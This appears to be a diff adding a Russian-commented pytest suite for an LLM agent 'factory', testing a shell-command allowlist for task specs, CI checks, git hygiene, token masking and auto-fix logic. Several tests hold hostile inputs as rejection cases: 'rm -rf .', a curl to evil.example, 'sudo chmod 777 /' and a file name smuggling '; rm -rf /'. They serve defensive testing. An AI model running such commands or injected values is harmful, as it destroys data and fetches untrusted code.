@@ -1,0 +1,847 @@
+"""Тесты качества результата: проектный CI, песочница test_spec, гигиена git.
+
+Каждый блок закрывает дефект, найденный на живом прогоне real-7:
+  * задача коммитилась «принято с предупреждением», хотя проект был сломан;
+  * проза в test_spec уходила в shell как команда;
+  * `git add -A` затягивал в историю проекта мусор из рабочего каталога;
+  * токен из remote-URL попадал в лог push;
+  * мёртвый провайдер выигрывал у живого по размеру нетронутой квоты.
+"""
+
+from __future__ import annotations
+
+from pathlib import Path
+from types import SimpleNamespace
+
+import pytest
+
+from factory.agents.executor import TaskExecutor
+from factory.agents.ideation import IdeaScoutAgent
+from factory.agents.planner import PlanningCouncil
+from factory.agents.verifier import IndependentVerifier, SpecAudit
+from factory.config import Settings
+from factory.domain.idea import Idea, RevenueEstimate
+from factory.domain.llm import ProviderUsage, today_str
+from factory.domain.state import ProjectState, TaskRunState
+from factory.domain.task import Task, TaskGraph
+from factory.domain.verification import Finding, VerificationReport
+from factory.llm import LLMClient
+from factory.services.autofix import (
+    MAX_FIX_TASKS,
+    fix_tasks_from_report,
+    spec_for_finding,
+)
+from factory.services.budget_router import BudgetRouter
+from factory.services.git_service import GitService, mask_credentials
+from factory.services.plan_contracts import (
+    contract_feedback,
+    declared_files,
+    dependency_gaps,
+    missing_contract_files,
+)
+from factory.services.plan_coverage import (
+    coverage_feedback,
+    is_covered,
+    task_haystack,
+    uncovered_features,
+)
+from factory.services.project_check import (
+    detect_checks,
+    is_regression,
+    run_project_checks,
+)
+from factory.services.test_spec import is_executable_spec, spec_problems
+
+# ---------------------------------------------------------------- test_spec
+
+
+def test_prose_spec_is_not_executable():
+    problems = spec_problems("Проверить, что файл style.css содержит цвет #2563EB")
+    assert problems
+    assert any("allowlist" in p for p in problems)
+    assert not is_executable_spec("Проверить, что файл style.css содержит цвет")
+
+
+def test_redirect_is_rejected():
+    problems = spec_problems("grep -q '<form' index.html > /dev/null")
+    assert any("перенаправление" in p for p in problems)
+
+
+def test_package_install_is_rejected():
+    assert not is_executable_spec("npm install && test -f index.html")
+
+
+def test_multiline_spec_is_rejected():
+    assert not is_executable_spec("test -f index.html\ngrep -q x app.js")
+
+
+@pytest.mark.parametrize(
+    "spec",
+    [
+        "test -f index.html",
+        "grep -q '<form' index.html",
+        "python -m pytest -q tests/test_app.py",
+        "grep -q \"a > b\" notes.txt",  # «>» внутри кавычек — это литерал
+        "test -f a.html && grep -q '<h1' a.html",
+        "pytest -q",
+    ],
+)
+def test_allowlisted_commands_are_accepted(spec):
+    assert is_executable_spec(spec), spec_problems(spec)
+
+
+@pytest.mark.parametrize(
+    "spec",
+    [
+        "python -c \"import app\"",
+        "node -e \"require('./config.json')\"",
+    ],
+)
+def test_inline_interpreter_code_is_allowed(spec):
+    """Inline-код (-c/-e) — штатная проверка «импортируется / валиден JSON».
+
+    Он не опаснее pytest по собственным тестам проекта: тот и так исполняет
+    сгенерированный код. Песочница здесь про «одна команда, без записи в файлы
+    и без установки пакетов», а не про запрет любого кода.
+    """
+    assert is_executable_spec(spec), spec_problems(spec)
+
+
+@pytest.mark.parametrize(
+    "spec",
+    ["rm -rf .", "curl http://evil.example/x.sh", "sudo chmod 777 /"],
+)
+def test_dangerous_commands_are_rejected(spec):
+    """Утилиты не из allowlist не исполняются даже как часть связки."""
+    assert not is_executable_spec(spec)
+
+
+# ---------------------------------------------------------------- проектный CI
+
+
+def _project(tmp_path: Path) -> Path:
+    root = tmp_path / "proj"
+    root.mkdir()
+    return root
+
+
+def test_detect_checks_finds_syntax_and_pytest(tmp_path):
+    root = _project(tmp_path)
+    (root / "app.py").write_text("x = 1\n", encoding="utf-8")
+    tests_dir = root / "tests"
+    tests_dir.mkdir()
+    (tests_dir / "test_app.py").write_text("def test_ok():\n    assert True\n", encoding="utf-8")
+
+    kinds = detect_checks(root)
+    assert "syntax" in kinds
+    assert "pytest" in kinds
+
+
+def test_syntax_error_fails_ci(tmp_path):
+    root = _project(tmp_path)
+    (root / "app.py").write_text("def broken(:\n    pass\n", encoding="utf-8")
+
+    res = run_project_checks(root)
+    assert not res.ok
+    assert res.kind == "syntax"
+    assert "app.py" in res.detail
+
+
+def test_green_project_passes_ci(tmp_path):
+    root = _project(tmp_path)
+    (root / "app.py").write_text("def value():\n    return 1\n", encoding="utf-8")
+    tests_dir = root / "tests"
+    tests_dir.mkdir()
+    (tests_dir / "test_app.py").write_text(
+        "from app import value\n\n\ndef test_value():\n    assert value() == 1\n",
+        encoding="utf-8",
+    )
+
+    res = run_project_checks(root)
+    assert res.ok, res.detail
+
+
+def test_pytest_failure_fails_ci(tmp_path):
+    root = _project(tmp_path)
+    (root / "app.py").write_text("def value():\n    return 1\n", encoding="utf-8")
+    tests_dir = root / "tests"
+    tests_dir.mkdir()
+    (tests_dir / "test_app.py").write_text(
+        "from app import value\n\n\ndef test_value():\n    assert value() == 2\n",
+        encoding="utf-8",
+    )
+
+    res = run_project_checks(root)
+    assert not res.ok
+    assert res.kind == "pytest"
+
+
+def test_failure_already_present_is_not_a_regression(tmp_path):
+    """Красные тесты «следующей» задачи не должны блокировать текущую."""
+    root = _project(tmp_path)
+    (root / "app.py").write_text("def value():\n    return 1\n", encoding="utf-8")
+    tests_dir = root / "tests"
+    tests_dir.mkdir()
+    (tests_dir / "test_app.py").write_text(
+        "from app import value\n\n\ndef test_value():\n    assert value() == 2\n",
+        encoding="utf-8",
+    )
+
+    baseline = run_project_checks(root)
+    assert not baseline.ok
+    assert not is_regression(baseline, baseline)  # та же поломка, что и была
+
+    (root / "app.py").write_text("def value(:\n", encoding="utf-8")
+    worse = run_project_checks(root)
+    assert is_regression(worse, baseline)  # стало хуже — блокируем
+
+
+def test_env_issue_is_not_a_regression():
+    res = run_project_checks(Path("/nonexistent-project-dir"))
+    assert res.ok  # нет каталога — не повод валить задачу
+
+
+# ---------------------------------------------------------------- исполнитель
+
+
+def _executor(workdir: Path, tmp_path: Path) -> TaskExecutor:
+    settings = Settings(
+        env="test",
+        llm_backend="mock",
+        gates_dir=str(tmp_path / "gates"),
+        workdir_root=str(tmp_path / "projects"),
+        checkpoint_db_path=str(tmp_path / "ckpt.sqlite3"),
+    )
+    settings.ensure_dirs()
+    llm = LLMClient(settings)
+    router = BudgetRouter(llm, mock_fallback=True)
+    state = ProjectState.from_tasks("p1", {"T1": TaskRunState(status="pending")})
+    return TaskExecutor(llm, GitService(workdir), router, state)
+
+
+def _task(spec: str = "") -> Task:
+    return Task(
+        task_id="T1",
+        title="Задача",
+        description="d",
+        acceptance_criteria=["готово"],
+        test_spec=spec,
+        estimated_minutes=30,
+    )
+
+
+def test_broken_code_is_rejected_instead_of_warning(tmp_path):
+    """Сломанный импорт/синтаксис — ошибка задачи, а не «принято с предупреждением»."""
+    root = _project(tmp_path)
+    (root / "app.py").write_text("def value():\n    return 1\n", encoding="utf-8")
+    git = GitService(root)
+    git.init()
+    executor = _executor(root, tmp_path)
+    baseline = executor._project_checks()
+    assert baseline.ok
+
+    git.write_files({"app.py": "def value(:\n    return 1\n"})
+    failure, _notes = executor._verify_written(_task("test -f app.py"), baseline)
+
+    assert failure.startswith("CI проекта красный")
+    assert "app.py" in failure
+
+
+def test_prose_spec_does_not_fail_green_code(tmp_path):
+    """Проза в test_spec — заметка, а не провал: код проверяет проектный CI."""
+    root = _project(tmp_path)
+    (root / "app.py").write_text("VALUE = 1\n", encoding="utf-8")
+    git = GitService(root)
+    git.init()
+    executor = _executor(root, tmp_path)
+    baseline = executor._project_checks()
+
+    failure, notes = executor._verify_written(
+        _task("Проверить, что файл app.py содержит VALUE"), baseline,
+    )
+
+    assert failure == ""
+    assert any("не исполняемый" in n for n in notes)
+
+
+def test_failing_test_spec_is_a_task_failure(tmp_path):
+    root = _project(tmp_path)
+    (root / "app.py").write_text("VALUE = 1\n", encoding="utf-8")
+    git = GitService(root)
+    git.init()
+    executor = _executor(root, tmp_path)
+    baseline = executor._project_checks()
+
+    failure, _notes = executor._verify_written(_task("test -f missing.html"), baseline)
+    assert "test_spec не проходит" in failure
+
+
+# ---------------------------------------------------------------- гигиена git
+
+
+def test_commit_with_paths_ignores_junk(tmp_path):
+    """`git add -A` затягивал в историю мусор: коммитим только свои файлы."""
+    root = _project(tmp_path)
+    (root / "junk_without_ext").write_text("мусор\n", encoding="utf-8")
+    (root / "app.py").write_text("VALUE = 1\n", encoding="utf-8")
+    git = GitService(root)
+    git.init()
+
+    (root / "app.py").write_text("VALUE = 2\n", encoding="utf-8")
+    (root / "T2,").write_text("обрывок команды\n", encoding="utf-8")
+    git.commit_all("T1: задача", paths=["app.py"])
+
+    tracked = set(git.ls_files())
+    assert "app.py" in tracked
+    assert "T2," not in tracked
+    assert "junk_without_ext" in tracked  # попал только потому, что был в initial scaffold
+
+
+def test_mask_credentials_hides_token():
+    url = "https://x-access-token:ghp_secret123@github.com/user/repo.git"
+    masked = mask_credentials(url)
+    assert "ghp_secret123" not in masked
+    assert masked.startswith("https://***@github.com/")
+
+
+def test_git_error_text_has_no_token(tmp_path):
+    root = _project(tmp_path)
+    git = GitService(root)
+    git.init()
+    with pytest.raises(Exception) as excinfo:  # noqa: PT011 — любой GitError
+        git.push(branch="main")
+    assert "ghp_" not in str(excinfo.value)
+
+
+# ---------------------------------------------------------------- бюджет
+
+
+class _FakeLLM:
+    """Минимальный двойник LLMClient для BudgetRouter."""
+
+    def __init__(self, caps: dict[str, int], usage: dict[str, ProviderUsage]):
+        self._caps = caps
+        self._usage = usage
+
+    def usage(self):
+        return self._usage
+
+    def provider_config(self, name: str):
+        if name not in self._caps:
+            return None
+        return SimpleNamespace(enabled=True, free_daily_requests_limit=self._caps[name])
+
+    def spend_today_usd(self) -> float:
+        return 0.0
+
+
+def _usage(provider: str, requests: int, tokens: int) -> ProviderUsage:
+    return ProviderUsage(
+        provider=provider, date=today_str(),
+        requests_used=requests, tokens_used=tokens,
+    )
+
+
+def test_dead_provider_loses_to_alive():
+    """Мёртвый ключ (запросы есть, токенов нет) не должен выигрывать по квоте."""
+    llm = _FakeLLM(
+        caps={"openrouter": 10_000, "deepseek": 940},
+        usage={
+            "openrouter": _usage("openrouter", 1, 0),
+            "deepseek": _usage("deepseek", 60, 422_599),
+        },
+    )
+    router = BudgetRouter(llm)  # type: ignore[arg-type]
+    assignment = router.assign("free", "T1")
+    assert assignment.provider == "deepseek"
+
+
+def test_alive_provider_wins_tie_on_capacity():
+    llm = _FakeLLM(
+        caps={"openrouter": 100, "deepseek": 100},
+        usage={
+            "openrouter": _usage("openrouter", 0, 0),
+            "deepseek": _usage("deepseek", 1, 500),
+        },
+    )
+    router = BudgetRouter(llm)  # type: ignore[arg-type]
+    assert router.assign("free", "T1").provider == "deepseek"
+
+
+def test_local_ollama_used_when_free_quotas_exhausted():
+    llm = _FakeLLM(
+        caps={"openrouter": 1, "deepseek": 1, "ollama": 0},
+        usage={
+            "openrouter": _usage("openrouter", 1, 0),
+            "deepseek": _usage("deepseek", 1, 0),
+            "ollama": _usage("ollama", 100, 0),
+        },
+    )
+    router = BudgetRouter(llm)  # type: ignore[arg-type]
+    assignment = router.assign("free", "T1")
+    assert assignment.provider == "ollama"
+    assert assignment.needs_approval is False
+
+
+# ------------------------------------------------ покрытие идеи планом задач
+
+
+def _idea(features: list[str]) -> Idea:
+    return Idea(
+        title="VoiceOps",
+        description="Голосовые заметки превращаются в план задач",
+        target_market="Малый бизнес",
+        revenue_estimate_monthly_usd=RevenueEstimate(low=100, mid=500, high=2000),
+        effort_estimate_days=10,
+        competition_score=0.3,
+        confidence=0.7,
+        core_features=features,
+    )
+
+
+def _plan(*tasks: tuple[str, str, list[str]]) -> TaskGraph:
+    return TaskGraph(
+        architecture_summary="FastAPI + SQLite",
+        tech_stack=["python"],
+        tasks=[
+            Task(
+                task_id=f"T{i}",
+                title=title,
+                description=description,
+                acceptance_criteria=criteria,
+                test_spec="test -f app.py",
+                estimated_minutes=30,
+            )
+            for i, (title, description, criteria) in enumerate(tasks, start=1)
+        ],
+    )
+
+
+def test_covered_feature_needs_no_feedback():
+    idea = _idea(["Голосовые заметки"])
+    graph = _plan(
+        ("API заметок", "Принимает голосовые заметки и сохраняет их", ["POST /notes -> 201"]),
+    )
+    assert uncovered_features(idea, graph) == []
+    assert coverage_feedback(idea, graph) == ""
+
+
+def test_feature_without_task_is_reported():
+    """Функция идеи без задачи = продукт выйдет без неё (дефект real-7)."""
+    idea = _idea(["Голосовые заметки", "Напоминания по расписанию"])
+    graph = _plan(("API заметок", "Принимает голосовые заметки", ["POST /notes -> 201"]))
+    assert uncovered_features(idea, graph) == ["Напоминания по расписанию"]
+    assert "Напоминания по расписанию" in coverage_feedback(idea, graph)
+
+
+def test_feature_mention_in_acceptance_criteria_counts():
+    """Функция закрыта, если названа в критериях приёмки, а не только в title."""
+    idea = _idea(["Напоминания по расписанию"])
+    graph = _plan(("API заметок", "Принимает заметки", ["напоминание уходит по расписанию"]))
+    assert uncovered_features(idea, graph) == []
+
+
+def test_single_word_feature_is_covered_by_same_stem():
+    haystack = task_haystack(_plan(("Планировщик", "Шлёт напоминания", ["письмо уходит"])))
+    assert is_covered("напоминание", haystack)
+
+
+def test_empty_idea_has_nothing_to_cover():
+    assert uncovered_features(None, _plan(("API", "Что-то делает", ["ok"]))) == []
+    assert uncovered_features(_idea([]), None) == []
+
+
+def _plan_or_none() -> TaskGraph:
+    return _plan(("API заметок", "Принимает голосовые заметки", ["POST /notes -> 201"]))
+
+
+def test_planner_prompt_lists_idea_features():
+    """Планировщик видит обязательные функции идеи, а не только заголовок."""
+    council = PlanningCouncil(llm=SimpleNamespace())  # type: ignore[arg-type]
+    prompt = council._architect_prompt(_idea(["Напоминания по расписанию"]), None, "", None)
+    assert "ФУНКЦИИ ИДЕИ" in prompt
+    assert "Напоминания по расписанию" in prompt
+
+
+def test_planner_critic_returns_coverage_feedback_in_mock():
+    """Mock-режим: непокрытая функция всё равно даёт замечание, консенсуса нет."""
+    llm = SimpleNamespace(settings=SimpleNamespace(llm_backend="mock"))
+    council = PlanningCouncil(llm=llm)  # type: ignore[arg-type]
+    feedback = council._criticize(
+        SimpleNamespace(),  # type: ignore[arg-type]
+        _idea(["Напоминания по расписанию"]),
+        _plan_or_none(),
+    )
+    assert "НЕ ПОКРЫТЫ" in feedback
+    assert "Напоминания по расписанию" in feedback
+
+
+class _AuditLLM:
+    """LLM-двойник верификатора: вердикт аудита соответствия идее задан заранее."""
+
+    def __init__(self, audit: SpecAudit):
+        self.audit = audit
+
+    def complete_json(self, *args, **kwargs) -> SpecAudit:
+        return self.audit
+
+
+def test_verifier_blocks_uncovered_idea_feature(tmp_path):
+    """Функция идеи без задачи — блокирующая находка, а не «warning»."""
+    verifier = IndependentVerifier(
+        _AuditLLM(SpecAudit(matches_idea=True, gaps=[])), workdir=tmp_path,
+    )
+    report = VerificationReport(project_id="p1")
+    verifier._check_spec(report, _idea(["Напоминания по расписанию"]), _plan_or_none())
+
+    blocking = report.blocking_findings()
+    assert any("не покрыта планом" in f.title for f in blocking)
+    assert any("Напоминания по расписанию" in f.detail for f in blocking)
+    assert "spec:coverage" in report.checks_run
+    assert report.compute_verdict().verdict == "failed"
+
+
+def test_verifier_audit_gap_is_blocking(tmp_path):
+    """Пробел из LLM-аудита соответствия идее тоже блокирует вердикт."""
+    verifier = IndependentVerifier(
+        _AuditLLM(SpecAudit(matches_idea=False, gaps=["нет экспорта отчётов"])),
+        workdir=tmp_path,
+    )
+    report = VerificationReport(project_id="p1")
+    verifier._check_spec(report, _idea([]), _plan_or_none())
+    assert any(f.severity == "error" and "Пробел" in f.title for f in report.findings)
+
+
+def test_mock_idea_features_are_covered_by_mock_plan(tmp_path):
+    """Заглушки идеи и плана согласованы: mock-прогон не падает на покрытии."""
+    settings = Settings(
+        env="test",
+        llm_backend="mock",
+        gates_dir=str(tmp_path / "gates"),
+        workdir_root=str(tmp_path / "projects"),
+        checkpoint_db_path=str(tmp_path / "ckpt.sqlite3"),
+    )
+    llm = LLMClient(settings)
+    idea = IdeaScoutAgent(llm, source="grok").scout()
+    assert idea.core_features
+    graph, _comment = PlanningCouncil(llm).plan(idea)
+    assert graph is not None
+    assert uncovered_features(idea, graph) == []
+
+
+# ------------------------------------------------- контракты между задачами
+
+
+def _ctask(task_id: str, spec: str, depends: list[str] | None = None) -> Task:
+    return Task(
+        task_id=task_id,
+        title=f"Задача {task_id}",
+        description="делает часть продукта",
+        depends_on=depends or [],
+        acceptance_criteria=["критерий выполнен"],
+        test_spec=spec,
+        estimated_minutes=30,
+    )
+
+
+def _cgraph(*tasks: Task, contracts: list[str] | None = None) -> TaskGraph:
+    return TaskGraph(
+        architecture_summary="FastAPI + SQLite",
+        tech_stack=["python"],
+        contracts=contracts or [],
+        tasks=list(tasks),
+    )
+
+
+def test_shared_file_without_dependency_is_reported():
+    """T2 проверяет файл T1, но от T1 не зависит — исполнитель упадёт на T2."""
+    graph = _cgraph(
+        _ctask("T1", "test -f app/db.py"),
+        _ctask("T2", "grep -q get_session app/db.py"),
+    )
+    assert dependency_gaps(graph) == [("T2", "T1", "app/db.py")]
+    assert "не зависит от T1" in contract_feedback(graph)
+
+
+def test_dependency_through_chain_satisfies_contract():
+    """Транзитивная зависимость T3 -> T2 -> T1 закрывает контракт."""
+    graph = _cgraph(
+        _ctask("T1", "test -f app/db.py"),
+        _ctask("T2", "grep -q get_session app/db.py", ["T1"]),
+        _ctask("T3", "pytest -q tests/test_api.py", ["T2"]),
+    )
+    assert dependency_gaps(graph) == []
+    assert contract_feedback(graph) == ""
+
+
+def test_independent_files_are_not_contracts():
+    graph = _cgraph(
+        _ctask("T1", "test -f index.html"),
+        _ctask("T2", "test -f css/style.css"),
+    )
+    assert dependency_gaps(graph) == []
+
+
+def test_declared_contract_file_must_exist(tmp_path):
+    graph = _cgraph(
+        _ctask("T1", "test -f app/db.py"),
+        contracts=["app/db.py: get_session() -> Session", "POST /api/plans -> 201 {plan_id}"],
+    )
+    assert declared_files(graph.contracts) == ["app/db.py"]
+    assert missing_contract_files(graph, tmp_path) == ["app/db.py"]
+
+    (tmp_path / "app").mkdir()
+    (tmp_path / "app" / "db.py").write_text("def get_session():\n    ...\n", encoding="utf-8")
+    assert missing_contract_files(graph, tmp_path) == []
+
+
+def test_verifier_reports_missing_contract_file(tmp_path):
+    """Контракт плана без файла — блокирующая находка верификатора."""
+    graph = _cgraph(
+        _ctask("T1", "test -f app/db.py"),
+        contracts=["app/db.py: get_session() -> Session"],
+    )
+    verifier = IndependentVerifier(
+        _AuditLLM(SpecAudit(matches_idea=True, gaps=[])), workdir=tmp_path,
+    )
+    report = VerificationReport(project_id="p1")
+    verifier._check_contracts(report, graph)
+
+    blocking = report.blocking_findings()
+    assert any("Контракт плана не реализован" in f.title for f in blocking)
+    assert any(f.file == "app/db.py" for f in blocking)
+    assert "spec:contracts" in report.checks_run
+
+
+def test_planner_prompt_requires_contracts():
+    council = PlanningCouncil(llm=SimpleNamespace())  # type: ignore[arg-type]
+    prompt = council._architect_prompt(_idea([]), None, "", None)
+    assert "КОНТРАКТЫ МЕЖДУ ЗАДАЧАМИ" in prompt
+    assert "TaskGraph.contracts" in prompt
+
+
+def test_planner_critic_reports_contract_gap_in_mock():
+    llm = SimpleNamespace(settings=SimpleNamespace(llm_backend="mock"))
+    council = PlanningCouncil(llm=llm)  # type: ignore[arg-type]
+    draft = _cgraph(
+        _ctask("T1", "test -f app/db.py"),
+        _ctask("T2", "grep -q get_session app/db.py"),
+    )
+    feedback = council._criticize(
+        SimpleNamespace(),  # type: ignore[arg-type]
+        _idea([]),
+        draft,
+    )
+    assert "НАРУШЕНЫ КОНТРАКТЫ" in feedback
+    assert "app/db.py" in feedback
+
+
+# ----------------------------------------------- авто-фикс (lever 7)
+
+
+def _finding(
+    title: str = "CI проекта красный (syntax)",
+    severity: str = "error",
+    file: str = "",
+) -> Finding:
+    return Finding(
+        area="functional", severity=severity, title=title, detail="подробности", file=file,
+    )
+
+
+def _report(*findings: Finding) -> VerificationReport:
+    report = VerificationReport(project_id="p1")
+    report.findings.extend(findings)
+    return report.compute_verdict()
+
+
+def _fix_graph() -> TaskGraph:
+    return _cgraph(_ctask("T1", "test -f app/db.py"), _ctask("T2", "test -f app/main.py"))
+
+
+def test_blocking_findings_become_fix_tasks():
+    """Провал верификации -> задачи для исполнителя, а не «нужен человек»."""
+    report = _report(
+        _finding(file="app/db.py"),
+        _finding(title="мелкое замечание", severity="warning"),
+    )
+    tasks = fix_tasks_from_report(_fix_graph(), report, round_no=1)
+
+    assert len(tasks) == 1, "предупреждение не должно превращаться в задачу"
+    task = tasks[0]
+    assert task.task_id == "T3", "нумерация продолжает граф"
+    assert task.depends_on == []
+    assert task.assigned_tier == "free"
+    assert "Авто-фикс (раунд 1)" in task.title
+    assert task.test_spec == "test -f app/db.py"
+    assert spec_problems(task.test_spec) == [], "test_spec фикса — из allowlist"
+
+
+def test_fix_tasks_are_capped_and_deduped():
+    """Пять одинаковых находок -> одна задача; десять разных -> не больше MAX_FIX_TASKS."""
+    same = [_finding(file="app/db.py") for _ in range(5)]
+    assert len(fix_tasks_from_report(_fix_graph(), _report(*same))) == 1
+
+    many = [_finding(title=f"поломка {i}", file=f"app/m{i}.py") for i in range(10)]
+    tasks = fix_tasks_from_report(_fix_graph(), _report(*many))
+    assert len(tasks) == MAX_FIX_TASKS
+    assert [t.task_id for t in tasks] == ["T3", "T4", "T5"]
+
+
+def test_passed_report_has_nothing_to_fix():
+    report = _report(_finding(title="замечание", severity="warning"))
+    assert report.verdict == "passed"
+    assert fix_tasks_from_report(_fix_graph(), report) == []
+
+
+def test_fix_spec_is_always_executable():
+    """Путь с пробелом/мусором не попадает в shell — остаётся безопасный no-op."""
+    assert spec_for_finding(_finding(file="app/db.py")) == "test -f app/db.py"
+    assert spec_for_finding(_finding(file="")) == "test -d ."
+    assert spec_for_finding(_finding(file="app/my file.py")) == "test -d ."
+    assert spec_for_finding(_finding(file="app/x.py; rm -rf /")) == "test -d ."
+
+
+def test_route_after_execution_runs_pending_fix_before_failed_task():
+    """Упавшая задача не должна съедать очередь: свежий фикс — первым."""
+    from factory.graph.builder import FactoryGraph
+
+    graph = _cgraph(_ctask("T1", "test -f app/db.py"), _ctask("T9", "test -f app/db.py"))
+    router = FactoryGraph.__new__(FactoryGraph)
+
+    with_pending = {
+        "task_graph": graph.model_dump(),
+        "project_state": {
+            "project_id": graph.project_id,
+            "tasks": {"T1": {"status": "failed"}, "T9": {"status": "pending"}},
+        },
+    }
+    assert router._route_after_execution(with_pending) == "execution"
+
+    nothing_left = {
+        "task_graph": graph.model_dump(),
+        "project_state": {
+            "project_id": graph.project_id,
+            "tasks": {"T1": {"status": "failed"}, "T9": {"status": "done"}},
+        },
+    }
+    assert router._route_after_execution(nothing_left) == "qa"
+
+
+@pytest.fixture()
+def graph_env(tmp_path):
+    """Граф в mock-режиме: нужен для вызова verification_node с реальными зависимостями."""
+    import os
+
+    os.environ["FACTORY_ENV"] = "test"
+    os.environ["FACTORY_LLM_BACKEND"] = "mock"
+    os.environ["FACTORY_AUTO_APPROVE_GATES"] = "true"
+    os.environ["FACTORY_VERIFICATION_ENABLED"] = "true"
+    os.environ["FACTORY_CHECKPOINT_DB_PATH"] = str(tmp_path / "ckpt.sqlite3")
+    os.environ["FACTORY_WORKDIR_ROOT"] = str(tmp_path / "projects")
+    os.environ["FACTORY_GATES_DIR"] = str(tmp_path / "gates")
+
+    from factory.config import get_settings
+
+    get_settings.cache_clear()
+    yield tmp_path
+    for key in (
+        "FACTORY_ENV", "FACTORY_LLM_BACKEND", "FACTORY_AUTO_APPROVE_GATES",
+        "FACTORY_VERIFICATION_ENABLED", "FACTORY_CHECKPOINT_DB_PATH",
+        "FACTORY_WORKDIR_ROOT", "FACTORY_GATES_DIR",
+    ):
+        os.environ.pop(key, None)
+    get_settings.cache_clear()
+
+
+def _verification_state(graph: TaskGraph, pid: str, **extra) -> dict:
+    runs = {t.task_id: TaskRunState(status="done") for t in graph.tasks}
+    return {
+        "project_id": pid,
+        "task_graph": graph.model_dump(),
+        "project_state": ProjectState.from_tasks(pid, runs).model_dump(),
+        "exec_results": [],
+        **extra,
+    }
+
+
+def test_verification_failure_revives_task_not_gate(graph_env):
+    """Провал верификации: незавершённая задача возвращается в очередь, а не в «нужен человек».
+
+    Инцидент real-9: находка «test_spec задачи не проходит» превращалась в новую
+    задачу «Авто-фикс (раунд 1)» с `test_spec = test -d .` — она физически не
+    могла создать нужный файл, а исходная задача так и оставалась done.
+    """
+    from factory.graph.builder import create_factory_graph
+    from factory.graph.nodes import verification_node
+
+    g = create_factory_graph()
+    try:
+        pid = "autofix1"
+        (Path(g.settings.workdir_root) / pid).mkdir(parents=True, exist_ok=True)
+        graph = _cgraph(_ctask("T1", "test -f app/db.py"))
+        out = verification_node(_verification_state(graph, pid), g.deps)
+
+        assert not out.get("verification_gate_id"), "человека зовут только после раундов фикса"
+        assert out["autofix_rounds"] == 1
+        assert out["verification_attempts"] == 0, "новый раунд — свежий бюджет попыток"
+        tasks = TaskGraph.model_validate(out["task_graph"]).tasks
+        assert [t.task_id for t in tasks] == ["T1"], "задача-пустышка не создаётся"
+        assert out["project_state"]["tasks"]["T1"]["status"] == "pending", "T1 снова в очереди"
+        assert any("revive T1" in line for line in out["audit_log"])
+    finally:
+        g.close()
+
+
+def test_verification_failure_creates_fix_task_with_real_spec(graph_env):
+    """Настоящая находка (контракт/файл) по-прежнему становится задачей-фиксом.
+
+    `test_spec` фикса берётся из исходной задачи (или из файла находки), а не
+    всегда `test -d .`: иначе фикс «проходит» правкой state.json, ничего не создав.
+    """
+    from factory.graph.builder import create_factory_graph
+    from factory.graph.nodes import verification_node
+
+    g = create_factory_graph()
+    try:
+        pid = "autofix3"
+        (Path(g.settings.workdir_root) / pid).mkdir(parents=True, exist_ok=True)
+        graph = _cgraph(
+            _ctask("T1", "test -f app/db.py"),
+            contracts=["app/db.py: get_session()"],
+        )
+        out = verification_node(_verification_state(graph, pid), g.deps)
+
+        tasks = TaskGraph.model_validate(out["task_graph"]).tasks
+        assert [t.task_id for t in tasks] == ["T1", "T2"], "находка о контракте -> задача-фикс"
+        fix = tasks[1]
+        assert "Контракт плана не реализован" in fix.title
+        assert fix.test_spec == "test -f app/db.py", "спека фикса проверяет суть"
+        statuses = out["project_state"]["tasks"]
+        assert statuses["T1"]["status"] == "pending", "исходная задача тоже вернулась в очередь"
+        assert statuses["T2"]["status"] == "pending"
+        audit = [line for line in out["audit_log"] if "autofix round" in line]
+        assert audit and "revive T1" in audit[0] and "T2" in audit[0]
+    finally:
+        g.close()
+
+
+def test_verification_escalates_when_autofix_rounds_exhausted(graph_env):
+    from factory.graph.builder import create_factory_graph
+    from factory.graph.nodes import verification_node
+
+    g = create_factory_graph()
+    try:
+        pid = "autofix2"
+        (Path(g.settings.workdir_root) / pid).mkdir(parents=True, exist_ok=True)
+        graph = _cgraph(_ctask("T1", "test -f app/db.py"))
+        state = _verification_state(
+            graph, pid, autofix_rounds=g.settings.autofix_max_rounds,
+        )
+        out = verification_node(state, g.deps)
+
+        assert out.get("verification_gate_id"), "раунды кончились — нужен человек"
+        assert out["verification_report"]["verdict"] == "escalated"
+        assert "autofix_rounds" not in out
+    finally:
+        g.close()
